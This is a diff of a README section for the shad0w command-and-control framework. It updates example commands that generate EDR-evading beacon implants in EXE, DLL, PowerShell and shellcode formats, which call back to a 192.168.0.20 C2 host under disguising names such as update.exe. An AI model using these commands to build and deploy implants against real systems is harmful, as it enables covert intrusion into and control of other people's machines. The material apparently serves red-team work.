@@ -163,7 +163,7 @@ To compile the beacon in debug mode, use the -d flag.
 Generate a secure staged beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure -H 192.168.1.5 -f exe -o update.exe
+shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f exe -o update-staged.exe
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
 make the payload a lot more resistant to EDR products, but can also make it more unstable.
 It has been tested on:
@@ -174,10 +174,10 @@ It may work on other systems as well.
 [+] Created update.exe (340992 bytes)
 ```
 
-Generate a secure static beacon in DLL format.
+Generate a secure static beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure/static -H 192.168.1.5 -f dll -o update.dll
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f exe -o update.exe
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
 make the payload a lot more resistant to EDR products, but can also make it more unstable.
 It has been tested on:
@@ -188,24 +188,25 @@ It may work on other systems as well.
 Static payloads can be very large and much easier to detect. For use in droppers, loaders, 
 exploits, etc, staged payloads are recommended as they are much smaller and easier to use.
 
-[+] Created update.dll (753648 bytes)
+[+] Created update.exe (673792 bytes)
 ```
 
-Generate a secure static beacon in PowerShell format.
+Generate a secure static beacon in DLL format. Size: 753648 bytes
 
 ```
-shad0w beacon -p x64/windows/secure/static -H 192.168.1.5 -f psh -o update.psh
-The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
-make the payload a lot more resistant to EDR products, but can also make it more unstable.                                                       
-It has been tested on:                                                                                                                           
-    x64 Windows 8.1, x64 Windows 10 (Pro & Enterprise)                                                                                           
-    x64 Windows Server 2019                                                                                                                      
-It may work on other systems as well.                                                                                                            
-                                                                                                                                                 
-Static payloads can be very large and much easier to detect. For use in droppers, loaders, 
-exploits, etc, staged payloads are recommended as they are much smaller and easier to use.                                                       
-                                                                                                                                                 
-[+] Created update.psh (3264020 bytes)
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f dll -o update.dll
+```
+
+Generate a secure static beacon in PowerShell format. Size: 3263906 bytes
+
+```
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f psh -o update.psh
+```
+
+Generate a secure static beacon in ShellCode format. Size: 661664 bytes
+
+```
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f raw -o update.raw
 ```
 
 # Setting Up the C2
